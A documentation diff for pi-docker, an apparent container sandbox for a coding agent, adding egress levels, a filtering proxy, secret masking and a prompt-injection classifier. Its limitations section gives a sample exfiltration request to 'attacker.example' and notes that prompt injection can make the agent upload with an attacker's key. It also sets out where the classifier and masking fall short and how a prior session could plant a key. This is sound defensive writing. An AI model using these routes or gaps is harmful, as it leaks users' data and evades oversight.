@@ -16,6 +16,11 @@ the damage to the project you started it in.
 | Host resources | Memory, process and optional CPU limits. tmpfs mounts are size-limited. |
 | Git hooks | `.git/hooks` and `.git/config` are read-only, so the agent cannot add a hook, `core.hooksPath`, `core.fsmonitor` or a filter driver that git on the host would run. |
 | Network exposure | No ports are published, except the OAuth callback ports during `--login`, and then only on `127.0.0.1`. |
+| Uploads to arbitrary hosts | Levels 1 and 2: pi sits on an internal network without a route out. A proxy per session only lets the provider hosts and `--allow` hosts through. External names do not resolve, so DNS cannot carry data out either. |
+| Uploads to the provider with foreign keys | Level 2 (default): requests to provider hosts must carry your own credentials, learned from pi's login and `--env` at the start and from token refreshes. |
+| Known secrets and personal data | Levels 2 and 3: keys, private keys, JWTs, IBANs, card numbers, e-mail addresses, phone numbers and IP addresses are masked in every request before it leaves. |
+| Uploads to web hosts | Levels 2 and 3 (default is 2): the web is read-only. Only `GET` and `HEAD` without a body reach hosts that are not on your list; WebSockets and URLs over 1024 characters are refused. Sending data needs a host in `~/.config/pi-docker/allow.txt` or `--allow HOST`. The file stays on your machine and is mounted read-only into the proxy, so the agent cannot edit it. |
+| Prompt injections in web pages | Level 3: pi-guard, a local classifier, reads every web response before the agent does. Flagged pages are blocked; `--trust HOST` skips a host. |
 
 ## What the container does NOT protect
 
@@ -30,9 +35,41 @@ IDE that trusts it, that code runs **on your host without a sandbox**. Review
 changes to such files before you run them on the host. Better still, run them
 in the container (`pi-docker --shell`).
 
-**Network access.** The container has full outbound network access. The agent
-can upload project files, or your pi credentials, anywhere. An egress
-allowlist is planned but not built yet.
+**Allowed hosts.** Level 1 does not look into the traffic. Anything the agent
+sends to an allowed host goes through, including uploads to the model
+provider with an API key the agent chose, such as an attacker's key from a
+prompt injection. Level 2 stops foreign keys at the provider, but anything
+the agent sends with your own credentials reaches your account, and every
+`--allow` host gets whatever the agent sends, masked. Level 0
+(`--open-network`) and `--login` runs have full outbound network access. The
+PowerShell wrapper has no network levels yet.
+
+**Reads can carry data.** The web is read-only, but a `GET` still sends its
+URL. An injected agent can fetch `https://attacker.example/?q=<text>`, and the
+attacker reads the query. Known secret formats are masked in URLs and the
+length is limited to 1024 characters, but other text goes through. For a
+project where this matters, use level 1, which allows no web at all.
+
+**Allowed hosts.** Every host in the allow file and every `--allow` host receives whatever the agent sends,
+masked. Allow narrow, and only for the task.
+
+**pi-guard is a classifier.** It misses injections that read like ordinary
+text, and only reads the first 16 windows of 510 tokens of a page. Content
+that does not come from the web, such as a README in the project or a
+dependency, is never scanned.
+
+**Masking is pattern matching.** It finds the listed formats. A password in
+prose, a key split across lines, an encoded value or your source code itself
+are not masked.
+
+**The login file at the start.** Level 2 trusts every credential in
+`~/.pi-docker/agent/auth.json` when a session starts. The agent can write
+that file, so an agent of an earlier session could plant a key there. Check
+the file if you suspect misuse; `pi-docker` reads it only once per session.
+
+**The session CA.** Level 2 decrypts all traffic of the agent. The CA key
+stays in the proxy container and a temporary directory on your host, and is
+deleted when the session ends.
 
 **Your pi credentials.** The agent can read `~/.pi/agent/auth.json` inside the
 container; pi needs it. Use a login or an API key you can revoke, and revoke
@@ -61,6 +98,10 @@ container with the same rights as the agent.
 | Option | Risk |
 |---|---|
 | `--unsafe-git` | The agent can install git hooks that run on your host. |
+| `--open-network`, `--level 0` | The agent can reach and upload to any host. |
+| `--allow HOST` | The agent can send data to `HOST`. |
+| `mounts.txt` | Every listed path is readable by the agent, and so by your model provider. |
+| `rw` in `mounts.txt`, `--mount-rw` | The agent can change those files. Anything your unsandboxed tools later read from them, notes included, can carry an injection into those sessions. Commits stay on you: `.git` is never mounted writable. |
 | `--env NAME` | The agent can read the value. |
 | `--mount-ro PATH` | The agent can read and upload the path. |
 | `PI_DOCKER_HOME=~/.pi` | The agent can change your host pi config. Never do this. |
